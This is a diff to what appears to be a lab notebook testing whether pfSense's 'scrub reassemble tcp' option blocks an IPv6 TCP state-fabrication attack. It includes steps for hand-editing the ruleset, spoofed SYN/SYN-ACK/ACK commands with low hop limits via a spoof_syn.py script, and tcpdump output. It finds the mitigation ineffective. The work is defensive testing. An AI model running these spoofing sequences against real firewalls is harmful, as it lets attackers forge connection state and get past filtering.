@@ -97,6 +97,7 @@ netstat -rn
 pfctl -s nat      # confirm no active NAT translation
 pfctl -s state    # watch state table during tests
 pfctl -st         # state timeouts settings (-s timeouts)
+pfctl -F state    # Flush state table
 
 # Watch for blocked traffic while testing:
 tail -f /var/log/filter.log
@@ -255,3 +256,163 @@ Same listener note as IPv4 — have `nc -6 -l 4444` running on Server first, so 
 Same 3 commands, `--hlim 64` instead of `--hlim 3`.
 
 Confirmed: `pfctl -s state` shows `TIME_WAIT:TIME_WAIT` (real Client gets an unsolicited SYN-ACK and fires a real RST), in contrast to the clean `ESTABLISHED:ESTABLISHED` path at HLIM=3.
+
+---
+
+## Testing `scrub reassemble tcp` mitigation — IPv6
+
+**Status: tested, confirmed working as a per-flow TTL/HLIM floor, confirmed NOT
+sufficient to stop the state-fabrication attack.**
+
+### Why this needs a manual edit, not a GUI toggle
+
+pfSense's web GUI only exposes a global "Disable Firewall Scrub" checkbox
+(System > Advanced > Firewall & NAT). Left unchecked (the default), pfSense
+auto-generates `scrub on $LAN/$WAN inet6 all fragment reassemble` for every
+interface — confirmed against a real pfSense-generated ruleset in Netgate's own
+bug tracker (redmine.pfsense.org #12872). **`fragment reassemble` and
+`reassemble tcp` are different scrub options** — the GUI only ever emits the
+former. `reassemble tcp` (the stateful TCP normalizer that enforces a TTL/HLIM
+floor per state) has no GUI exposure in any pfSense version checked and has to
+be hand-added to the compiled ruleset.
+
+### Enabling it
+
+```bash
+# On pfSense console (option 8, Shell) or SSH:
+
+# 1. See the current auto-generated scrub lines (macros $LAN/$WAN are left
+#    unexpanded in this file — pfctl resolves them at load time)
+pfctl -sr | grep -i scrub
+
+# 2. Back up the currently-loaded compiled ruleset
+cp /tmp/rules.debug /tmp/rules.debug.bak
+
+# 3. Edit /tmp/rules.debug directly (vi) — append " reassemble tcp" to the end
+#    of the $LAN and $WAN inet6 lines, e.g.:
+#      scrub on $LAN inet6 all     fragment reassemble reassemble tcp
+#    ("fragment reassemble"/"reassemble tcp" are independent scrub-opt clauses;
+#    order and spacing don't matter beyond both being present on the line)
+
+# 4. Load the modified ruleset directly (bypasses config.xml/filter_configure —
+#    kernel-level only, same non-persistence as the route-add workaround used
+#    elsewhere in this doc; doesn't survive rc.filter_configure or reboot,
+#    which is fine for a verification run)
+pfctl -f /tmp/rules.debug
+
+# 5. Confirm it took
+pfctl -sr | grep -i scrub
+# -> expect "... inet6 all fragment reassemble reassemble tcp" on both LAN and WAN
+```
+
+### Known confound, ruled out
+
+FreeBSD pf has a long-standing bug (FreeBSD PR 172648) where `reassemble tcp` can
+corrupt the IPv6 TCP checksum on SYN-ACK packets when TCP timestamps (RFC 1323)
+are in use — IPv4 unaffected. Re-ran the plain IPv6 `nc -6` connectivity test
+(no attackers) after enabling the rule: **passed, ordinary IPv6 TCP unaffected**
+in this build. Confound ruled out before trusting the results below.
+
+### Test 1 — HLIM=3 alone (baseline: does a flow with no prior floor still die?)
+
+```bash
+# Server:
+nc -6 -l 4444
+
+# Client (real address, single packet, no prior packet on this flow):
+python3 spoof_syn.py --v6 --src fd00:10::10 --dst fd01:2::10 \
+    --sport 51000 --dport 4444 --hlim 3 --flags S --seq 1000
+```
+
+**Result: Server never receives it.** No packet appears in a `tcpdump -i eth0 -n
+host fd00:10::10` capture on Server. Confirms the floor is self-seeded per flow —
+with nothing established yet, HLIM=3 dies at RouterB exactly as it does without
+the scrub rule active.
+
+### Test 2 — HLIM=4 then HLIM=3 on the same flow (does an established floor rescue a later low-HLIM packet?)
+
+Suppress Client's own kernel from auto-RSTing the real SYN-ACK it's about to
+receive (it was never Client's own socket that sent the raw SYN, so the kernel
+would otherwise tear the state down immediately):
+
+```bash
+# On Client, before sending anything:
+nft add table inet filter
+nft add chain inet filter input { type filter hook input priority 0 \; }
+nft add rule inet filter input tcp dport 51000 counter drop
+```
+
+```bash
+# Server — listener + capture:
+nc -6 -l 4444 &
+tcpdump -i eth0 -n host fd00:10::10
+
+# Client — packet 1: HLIM=4, genuinely reaches Server, establishes a floor
+python3 spoof_syn.py --v6 --src fd00:10::10 --dst fd01:2::10 \
+    --sport 51000 --dport 4444 --hlim 4 --flags S --seq 1000
+
+# Client — packet 2: SAME src port (same flow/state), HLIM=3 — on its own
+# (per Test 1) this dies at RouterB
+python3 spoof_syn.py --v6 --src fd00:10::10 --dst fd01:2::10 \
+    --sport 51000 --dport 4444 --hlim 3 --flags S --seq 1000
+```
+
+**Result: both packets reach Server.**
+
+```
+listening on eth0, link-type EN10MB (Ethernet), snapshot length 262144 bytes
+02:08:04.667761 IP6 fd00:10::10.51000 > fd01:2::10.4444: Flags [S], seq 1000, win 8192, length 0
+02:08:04.667786 IP6 fd01:2::10.4444 > fd00:10::10.51000: Flags [S.], seq 2259631232, ack 1001, win 64800, options [mss 1440], length 0
+02:08:05.729531 IP6 fd01:2::10.4444 > fd00:10::10.51000: Flags [S.], seq 2259631232, ack 1001, win 64800, options [mss 1440], length 0
+02:08:07.777576 IP6 fd01:2::10.4444 > fd00:10::10.51000: Flags [S.], seq 2259631232, ack 1001, win 64800, options [mss 1440], length 0
+02:08:11.524641 IP6 fd00:10::10.51000 > fd01:2::10.4444: Flags [S], seq 1000, win 8192, length 0
+02:08:11.524657 IP6 fd01:2::10.4444 > fd00:10::10.51000: Flags [S.], seq 2259631232, ack 1001, win 64800, options [mss 1440], length 0
+02:08:15.586407 IP6 fd01:2::10.4444 > fd00:10::10.51000: Flags [S.], seq 2259631232, ack 1001, win 64800, options [mss 1440], length 0
+02:08:23.777411 IP6 fd01:2::10.4444 > fd00:10::10.51000: Flags [S.], seq 2259631232, ack 1001, win 64800, options [mss 1440], length 0
+```
+
+Line 5 (`02:08:11`) is a genuine second SYN from Client — not a Server-side
+retransmit artifact (those are lines 3/4/7/8, source Server, on a doubling
+backoff: ~1.06s/2.05s/4.06s/8.19s). Server's near-instant (16µs) reply to it,
+reusing the same ISN (`2259631232`), is the standard kernel behavior for a
+duplicate SYN arriving on an already-half-open connection — i.e. Server treated
+packet 2 as belonging to the same pending connection as packet 1, meaning packet
+2 reached it. Cleanup after: `pkill nc` on Server, `nft delete table inet
+filter` on Client.
+
+**Conclusion from Tests 1+2:** the TTL/HLIM floor enforcement in `reassemble tcp`
+is real and does engage — but only within a flow that already has an established
+floor from an earlier, higher-value packet. A flow that starts low from its very
+first packet has no floor to compare against and is unaffected.
+
+### Test 3 — full attack re-run with `reassemble tcp` active
+
+Exactly the original 3-command IPv6 attack sequence (uniform HLIM=3 throughout,
+no prior higher-HLIM packet on this flow):
+
+```bash
+nc -6 -l 4444   # Server, real listener first
+
+python3 spoof_syn.py --v6 --src fd00:10::10 --dst fd01:2::10 \
+    --sport 51000 --dport 4444 --hlim 3 --flags S --seq 1000
+python3 spoof_syn.py --v6 --src fd01:2::10 --dst fd00:10::10 \
+    --sport 4444 --dport 51000 --hlim 3 --flags SA --seq 2000 --ack 1001
+python3 spoof_syn.py --v6 --src fd00:10::10 --dst fd01:2::10 \
+    --sport 51000 --dport 4444 --hlim 3 --flags A --seq 1001 --ack 2001
+```
+
+**Result: attack still succeeds.** `pfctl -s state` progresses `SYN_SENT:CLOSED`
+→ `ESTABLISHED:SYN_SENT` → `ESTABLISHED:ESTABLISHED`, identical to the
+unmitigated run — `reassemble tcp` does not stop it.
+
+### Finding
+
+`reassemble tcp`'s TTL/HLIM floor enforcement is real and measurable (Test 2),
+but only applies within an already-established flow — it provides no protection
+against a flow that is uniformly low-TTL from its first packet (Test 1), which is
+precisely the structure of the state-fabrication attack under study (Test 3).
+The documented mitigation is mechanistically the wrong defense for this attack
+class: it catches mid-flow TTL evasion (an attacker's low-TTL packet inserted
+into an already-legitimate, higher-TTL flow), not single-shot state fabrication
+where the entire forged flow is internally consistent from the first packet
+onward. Its also per connection so same source but different destination does not share the same ttl floor.
